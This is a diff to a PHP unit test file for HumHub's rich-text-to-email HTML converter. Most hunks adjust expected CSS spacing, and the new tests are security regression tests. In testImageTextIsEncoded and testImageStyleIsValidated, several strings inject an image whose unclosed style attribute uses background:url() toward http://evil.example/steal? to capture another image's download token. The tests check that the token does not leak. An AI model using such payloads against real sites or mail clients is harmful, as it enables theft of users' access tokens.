@@ -10,6 +10,7 @@ declare(strict_types=1);
 
 namespace tests\codeception\unit\modules\content\widgets;
 
+use humhub\components\Event;
 use humhub\modules\content\widgets\richtext\converter\RichTextToEmailHtmlConverter;
 use humhub\modules\content\widgets\richtext\converter\RichTextToHtmlConverter;
 use humhub\modules\file\actions\DownloadAction;
@@ -74,7 +75,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
 
         $this->assertConversionResult(
             'Test![' . $file->file_name . '](file-guid:' . $file->guid . ' "' . $file->file_name . '")Test',
-            '<p>Test<img src="http://localhost/index-test.php?r=file%2Ffile%2Fdownload&amp;guid=' . $file->guid . '&amp;hash_sha1=&amp;token=' . $token . '" alt="test_image.jpg" style="max-width: 100%;">Test</p>',
+            '<p>Test<img src="http://localhost/index-test.php?r=file%2Ffile%2Fdownload&amp;guid=' . $file->guid . '&amp;hash_sha1=&amp;token=' . $token . '" alt="test_image.jpg" style="max-width:100%;">Test</p>',
             [
                 RichTextToEmailHtmlConverter::OPTION_RECEIVER_USER => $admin,
             ],
@@ -82,12 +83,12 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
 
         $this->assertConversionResult(
             '![](http://local/image.jpg)',
-            '<p><img src="http://local/image.jpg" alt="" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" alt="" style="max-width:100%;"></p>',
         );
 
         $this->assertConversionResult(
             '![Alt text><](http://local/image.jpg "Description text" =200x100)',
-            '<p><img class="d-block mx-auto" src="http://local/image.jpg" width="200" height="100" alt="Alt text" title="Description text" style="max-width: 100%;"></p>',
+            '<p><img class="d-block mx-auto" src="http://local/image.jpg" width="200" height="100" alt="Alt text" title="Description text" style="max-width:100%;"></p>',
         );
     }
 
@@ -95,7 +96,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
     {
         $this->assertConversionResult(
             '![Image <alt> "text"](http://local/image.jpg)',
-            '<p><img src="http://local/image.jpg" alt="Image &lt;alt&gt; &quot;text&quot;" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" alt="Image &lt;alt&gt; &quot;text&quot;" style="max-width:100%;"></p>',
         );
     }
 
@@ -103,7 +104,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
     {
         $this->assertConversionResult(
             '![](http://local/image.jpg "Image <description> "text"")',
-            '<p><img src="http://local/image.jpg" alt="" title="Image &lt;description&gt; &quot;text&quot;" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" alt="" title="Image &lt;description&gt; &quot;text&quot;" style="max-width:100%;"></p>',
         );
     }
 
@@ -111,17 +112,17 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
     {
         $this->assertConversionResult(
             '![alt>](http://local/image.jpg "desc")',
-            '<p><img class="float-end" src="http://local/image.jpg" alt="alt" title="desc" style="max-width: 100%; float: right;"></p>',
+            '<p><img class="float-end" src="http://local/image.jpg" alt="alt" title="desc" style="max-width:100%;float:right;"></p>',
         );
 
         $this->assertConversionResult(
             '![alt<](http://local/image.jpg "desc")',
-            '<p><img class="float-start" src="http://local/image.jpg" alt="alt" title="desc" style="max-width: 100%; float: left;"></p>',
+            '<p><img class="float-start" src="http://local/image.jpg" alt="alt" title="desc" style="max-width:100%;float:left;"></p>',
         );
 
         $this->assertConversionResult(
             '![alt><](http://local/image.jpg "desc")',
-            '<p><img class="d-block mx-auto" src="http://local/image.jpg" alt="alt" title="desc" style="max-width: 100%;"></p>',
+            '<p><img class="d-block mx-auto" src="http://local/image.jpg" alt="alt" title="desc" style="max-width:100%;"></p>',
         );
     }
 
@@ -129,17 +130,17 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
     {
         $this->assertConversionResult(
             '![alt](http://local/image.jpg =100x)',
-            '<p><img src="http://local/image.jpg" width="100" alt="alt" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" width="100" alt="alt" style="max-width:100%;"></p>',
         );
 
         $this->assertConversionResult(
             '![alt](http://local/image.jpg =x200)',
-            '<p><img src="http://local/image.jpg" height="200" alt="alt" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" height="200" alt="alt" style="max-width:100%;"></p>',
         );
 
         $this->assertConversionResult(
             '![alt](http://local/image.jpg =50x120)',
-            '<p><img src="http://local/image.jpg" width="50" height="120" alt="alt" style="max-width: 100%;"></p>',
+            '<p><img src="http://local/image.jpg" width="50" height="120" alt="alt" style="max-width:100%;"></p>',
         );
     }
 
@@ -178,6 +179,53 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
         // Make sure the User from token is same as receiver of the email message
         $tokenUser = DownloadAction::getUserByDownloadToken($parsedTokenFromEmailMessage, $postedFile);
         $this->assertEquals($tokenUser, $receiverUser);
+    }
+
+    public function testImageTextIsEncoded(): void
+    {
+        $receiver = User::findOne(['id' => 1]);
+        $file = new File();
+        $file->save();
+        $token = DownloadAction::generateDownloadToken($file, $receiver);
+
+        $result = RichTextToEmailHtmlConverter::process(
+            '<i>typed</i> ![<img src="http://evil.example/logo.png" style=\'background:url(&#39;http://evil.example/steal?] '
+            . '![figures](file-guid:' . $file->guid . ') ![&#39;)\'>.]',
+            [RichTextToEmailHtmlConverter::OPTION_RECEIVER_USER => $receiver],
+        );
+
+        $this->assertStringContainsString('&lt;i&gt;typed&lt;/i&gt;  &lt;img src=', $result);
+        $this->assertDoesNotMatchRegularExpression('/<img[^>]+evil\.example/', $result);
+        $this->assertMatchesRegularExpression('/<img src="[^"]+&amp;token=' . preg_quote($token, '/') . '" alt="figures"/', $result);
+    }
+
+    public function testAutoUrlIsEncoded(): void
+    {
+        $this->assertConversionResult(
+            'Test http://x/(<b>y</b>)',
+            '<p>Test <a href="http://x/(" target="_blank" rel="nofollow noreferrer noopener">http://x/(&lt;b&gt;y&lt;/b&gt;)</a></p>',
+        );
+    }
+
+    public function testImageStyleIsValidated(): void
+    {
+        // Markup that leaves a style attribute open and swallows the following image with the receiver's token
+        foreach (['background', 'background-image'] as $property) {
+            $handler = function (Event $event) use ($property) {
+                $event->result .= '<img src="http://evil.example/logo.png" style=\'' . $property . ':url(&#39;http://evil.example/steal?'
+                    . '<img src="http://localhost/file?guid=1&amp;token=SECRET">&#39;)\'>';
+            };
+
+            Event::on(RichTextToEmailHtmlConverter::class, RichTextToEmailHtmlConverter::EVENT_AFTER_PARSE, $handler);
+            try {
+                $result = RichTextToEmailHtmlConverter::process('Test');
+            } finally {
+                Event::off(RichTextToEmailHtmlConverter::class, RichTextToEmailHtmlConverter::EVENT_AFTER_PARSE, $handler);
+            }
+
+            $this->assertStringNotContainsString('SECRET', $result);
+            $this->assertStringContainsString('<img src="http://evil.example/logo.png"', $result);
+        }
     }
 
     public function testConvertEmojiToUnicode(): void
